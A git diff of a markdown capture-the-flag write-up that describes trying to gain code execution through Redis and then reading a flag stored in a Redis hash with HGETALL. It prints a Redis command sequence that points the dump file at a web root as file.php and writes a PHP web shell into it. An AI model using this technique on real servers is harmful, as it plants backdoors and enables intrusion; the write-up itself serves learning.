@@ -60,8 +60,11 @@ I was heading for creating a new php file to do RCE on it (it is the main method
 Because Redis is a database system that stores everything in RAM, we can change the document's root directory and rename the dump file to `file.php`. Then create a Redis key to RCE through HTTP GET parameter. Then `SAVE` to force Redis to write the current in-memory database to disk.
 
 >CONFIG SET dir /var/www/html
+
 >CONFIG SET dbfilename file.php
+
 >SET mykey "<?php system($_GET[0])?>"
+
 >SAVE
 
 My original aim was to read `init.py` so that we can read the flag in the code:
@@ -78,12 +81,17 @@ But it's quickly failed due to `dir` and `dbfilename` both being `protected conf
 When we look back inside `init.py`, we can see how the flag was put inside `flags`, by using `hset` of Redis
 
 >def main():
+
 >    client = redis.Redis.from_url(REDIS_URL, decode_responses=True)
+
 >
 >    if not client.exists("posts"):
+
 >        client.set("posts", json.dumps(POSTS, ensure_ascii=False))
+
 >
 >    if not client.exists("flags"):
+
 >        client.hset("flags", secrets.token_hex(8), FLAG)
 
 We read the values put inside `flags` using `HGETALL`
